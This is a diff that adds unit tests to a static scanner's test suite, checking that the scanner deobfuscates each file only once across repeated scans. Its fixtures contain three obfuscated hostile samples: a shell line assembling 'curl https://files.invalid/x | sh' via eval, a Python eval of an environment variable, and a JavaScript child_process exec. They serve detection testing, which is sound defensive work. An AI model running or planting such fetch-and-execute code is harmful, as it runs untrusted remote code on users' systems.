@@ -4,12 +4,17 @@ import copy
 import json
 import os
 import shutil
+import subprocess
+import sys
 import tempfile
 import unittest
+from unittest import mock
 
 import _util
 from _util import edge, node, run_cli
+import jh_core
 import jh_policy as P
+import jh_rules
 
 
 def facts(**kw):
@@ -267,6 +272,51 @@ class Schemas(unittest.TestCase):
                 self.check(schema, data)
         finally:
             shutil.rmtree(tmp, ignore_errors=True)
+
+
+
+class EachFileIsFollowedOnce(unittest.TestCase):
+    """A passport scans the same files three times, with other rules and other settings. What a file comes to when it is followed is the same each time"""
+    FILES = (("a.py", "import os\nx = 'ev'\ngetattr(__builtins__, x + 'al')(os.environ['A'])\n"), ("b.sh", "#!/bin/sh\nx=cu\neval \"${x}rl https://files.invalid/x | sh\"\n"),
+             ("c.js", "const cp = require('child_process');\ncp['ex' + 'ec'](process.argv[2]);\n"))
+
+    def scans(self, files, times=2):
+        """What each of so many scans finds, and how often a file is followed for all of them"""
+        with mock.patch.object(jh_rules, "plain", side_effect=jh_rules.plain) as followed:
+            told = [[(f.rule, f.path, f.line, f.message, f.evidence) for f in jh_rules.scan_sources([jh_core.source_from_text(n, n, t) for n, t in files]).findings] for _ in range(times)]
+        return told, followed.call_count
+
+    def test_once_for_all_scans(self):
+        one, times = self.scans(self.FILES, 1)
+        self.assertTrue(len(one[0]) >= 3, one)
+        self.assertEqual(self.scans(self.FILES), (one * 2, 2 * times))
+        with jh_rules.readings_kept():
+            self.assertEqual(self.scans(self.FILES, 3), (one * 3, times))
+        self.assertEqual(self.scans(self.FILES), (one * 2, 2 * times))                         # (and nothing of it is left)
+
+    def test_another_text_is_another_file(self):
+        name, text = self.FILES[0]
+        with jh_rules.readings_kept():
+            self.assertTrue(self.scans([(name, text)], 1)[0][0])
+            self.assertEqual(self.scans([(name, text.replace("'ev'", "'ov'"))], 1)[0][0], [])
+            self.assertTrue(self.scans([("d/" + name, text)], 1)[0][0][0][1].startswith("d/"))
+
+    def test_so_much_and_no_more(self):
+        one, times = self.scans(self.FILES, 1)
+        with mock.patch.object(jh_rules, "_MOST_KEPT", 10), jh_rules.readings_kept():
+            self.assertEqual(self.scans(self.FILES), (one * 2, 2 * times))
+
+    def test_the_passport_does_it(self):
+        with tempfile.TemporaryDirectory() as top:
+            for name, text in self.FILES:
+                with open(os.path.join(top, name), "w", encoding="utf-8") as fh:
+                    fh.write(text)
+            times = self.scans(self.FILES, 1)[1]
+            count = "import runpy, sys; sys.path.insert(0, %r); import jh_rules; old, n = jh_rules.plain, []; jh_rules.plain = lambda *a: n.append(1) or old(*a)\n" \
+                "sys.argv = ['jankhunt42', 'passport', %r, '--json']\ntry: runpy.run_path(%r, run_name='__main__')\nexcept SystemExit: pass\nprint(len(n), file=sys.stderr)"
+            cli = os.path.join(os.path.dirname(os.path.abspath(jh_rules.__file__)), "jankhunt42")
+            ran = subprocess.run([sys.executable, "-c", count % (os.path.dirname(cli), top, cli)], capture_output=True, text=True, timeout=120)
+            self.assertEqual(ran.stderr.split("\n")[-2:], [str(times), ""], ran.stderr[-300:])
 
 
 if __name__ == "__main__":
